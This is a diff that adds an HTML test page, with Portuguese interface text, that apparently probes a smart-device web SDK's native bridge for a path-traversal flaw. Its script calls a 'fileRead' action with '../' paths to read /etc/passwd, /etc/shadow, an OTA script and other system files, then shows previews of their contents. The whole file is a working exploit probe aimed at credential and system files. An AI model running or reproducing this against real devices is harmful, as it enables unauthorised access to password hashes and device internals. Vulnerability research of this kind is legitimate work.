@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Traversal Test - 55A60QUV</title>
+<style>
+  html, body { margin: 0; padding: 0; background: #000; color: #ccc; font-family: monospace; }
+  #out { padding: 10px; white-space: pre-wrap; }
+  .ok { color: #8f8; } .err { color: #f88; } .warn { color: #fd6; }
+  button { background: #222; color: #8f8; border: 2px solid #8f8; padding: 10px 20px; margin: 10px; font-size: 16px; cursor: pointer; }
+  button:hover { background: #333; }
+</style>
+</head>
+<body>
+<button onclick="testTraversal()">TESTAR TRAVERSAL (../)</button>
+<div id="out">Clique para testar...</div>
+<script>
+(function () {
+  var el = document.getElementById("out");
+
+  function line(t, c) {
+    var d = document.createElement("div");
+    d.textContent = t;
+    if (c) d.className = c;
+    el.appendChild(d);
+  }
+
+  function hiCall(action, params) {
+    try {
+      if (typeof HiUtils_createRequest === "function") {
+        var r = HiUtils_createRequest(action, params);
+        if (r && typeof r === "object") return { ret: r.ret, msg: String(r.msg || "") };
+        return { value: String(r) };
+      }
+      return { error: "no bridge - HiUtils_createRequest not available" };
+    } catch (e) { return { exception: String(e) }; }
+  }
+
+  function isOk(ret) {
+    if (ret === true) return true;
+    if (typeof ret === "number") return ret !== 0;
+    if (typeof ret === "string") return ret !== "" && ret !== "0";
+    return false;
+  }
+
+  window.testTraversal = function() {
+    line("=== TESTE DE TRAVERSAL ===\n", "hdr");
+
+    // Testar leitura de arquivos sensíveis com ../
+    var TEST_PATHS = [
+      "../etc/passwd",
+      "../var/local/otaTest.sh",
+      "../APPS/websdk/Appinfo.json",
+      "../usr/local/bin/check_usb_key",
+      "../etc/shadow"
+    ];
+
+    for (var i = 0; i < TEST_PATHS.length; i++) {
+      var path = TEST_PATHS[i];
+      var r = hiCall("fileRead", { path: path, mode: 6 });
+
+      if (r.error) {
+        line("[" + r.error + "] " + path, "warn");
+      } else if (isOk(r.ret)) {
+        line("[OK] " + path + " (" + (r.msg ? r.msg.length : 0) + " bytes)", "ok");
+        line("  Preview: " + (r.msg ? r.msg.substring(0, 100) : "empty"), "ok");
+      } else {
+        line("[FAIL] " + path + " - " + (r.msg || "unknown error"), "err");
+      }
+    }
+
+    line("\n=== CONCLUSÃO ===");
+    line("Se '../etc/passwd' der OK → TRAVERSAL FUNCIONA", "ok");
+    line("Se retornar erro/bloqueado → TRAVERSAL BLOQUEADO", "warn");
+  };
+})();
+</script>
+</body>
+</html>
